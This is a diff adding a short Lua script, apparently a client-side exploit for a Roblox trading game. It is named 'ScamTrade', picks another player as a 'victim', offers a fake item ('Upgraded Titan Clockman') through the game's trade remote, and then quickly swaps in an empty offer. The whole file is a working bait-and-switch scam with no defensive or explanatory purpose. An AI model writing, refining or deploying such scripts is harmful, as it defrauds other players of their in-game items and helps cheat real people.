@@ -1,0 +1,25 @@
+local ScamTrade = {
+    victim = nil,
+    fakeItem = "Upgraded Titan Clockman"
+}
+
+local function findVictim()
+    for _, p in pairs(game.Players:GetPlayers()) do
+        if p ~= game.Players.LocalPlayer then
+            ScamTrade.victim = p
+            break
+        end
+    end
+end
+
+local function sendFakeTrade()
+    local remote = game:GetService("ReplicatedStorage"):FindFirstChild("TradeRequest")
+    if remote and ScamTrade.victim then
+        remote:FireServer(ScamTrade.victim, {[ScamTrade.fakeItem] = 1})
+        task.wait(0.3)
+        remote:FireServer(ScamTrade.victim, {})
+    end
+end
+
+findVictim()
+sendFakeTrade()
